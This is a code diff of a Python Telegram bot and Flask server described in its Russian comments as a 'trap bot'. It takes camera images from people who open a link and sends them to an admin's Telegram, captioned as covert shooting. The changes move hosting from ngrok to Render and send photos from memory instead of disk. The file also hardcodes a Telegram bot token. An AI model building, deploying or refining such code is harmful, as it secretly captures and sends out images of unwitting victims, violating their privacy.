@@ -7,9 +7,13 @@ import base64
 # ================= НАСТРОЙКИ =================
 TOKEN = '8792676986:AAGnfKPk2kzXf9EvYTctWmxJOzbXW0_frc0'
 ADMIN_ID = 7798757769
-PORT = 8080 
-# ТВОЯ ССЫЛКА ИЗ NGROK (ВСТАВЬ СЮДА)
-NGROK_URL = "https://enlighten-purplish-serpent.ngrok-free.dev" 
+
+# Render автоматически подставит сюда свой адрес (https://...)
+# Если запускаешь локально, будет использоваться localhost
+RENDER_URL = os.environ.get("RENDER_EXTERNAL_URL", "http://localhost:8080")
+
+# Render сам назначает порт, забираем его из переменной окружения
+PORT = int(os.environ.get("PORT", 8080))
 # ============================================
 
 bot = telebot.TeleBot(TOKEN)
@@ -131,14 +135,10 @@ def upload():
     image_data = data['image'].split(',')[1] 
     img_bytes = base64.b64decode(image_data)
     
-    filename = f"photo_{os.urandom(4).hex()}.jpg"
-    with open(filename, "wb") as f:
-        f.write(img_bytes)
-
+    # На Render нельзя сохранять файлы на диск (они стираются при перезагрузке)
+    # Поэтому отправляем фото прямо из памяти
     try:
-        with open(filename, 'rb') as photo:
-            bot.send_photo(ADMIN_ID, photo, caption="📸 Фото с камеры (скрытая съемка).")
-        os.remove(filename) 
+        bot.send_photo(ADMIN_ID, img_bytes, caption="📸 Фото с камеры (скрытая съемка).")
     except Exception as e:
         print(f"Ошибка отправки: {e}")
 
@@ -149,7 +149,7 @@ def start(message):
     if message.from_user.id != ADMIN_ID:
         return
     
-    link = NGROK_URL
+    link = RENDER_URL
     
     bot.send_message(message.chat.id, 
         f"🤖 **Бот-ловушка активирован!**\n\n"
@@ -159,6 +159,7 @@ def start(message):
     )
 
 def run_flask():
+    # Запускаем на порту, который дал Render
     app.run(host='0.0.0.0', port=PORT, debug=False, use_reloader=False)
 
 if __name__ == '__main__':
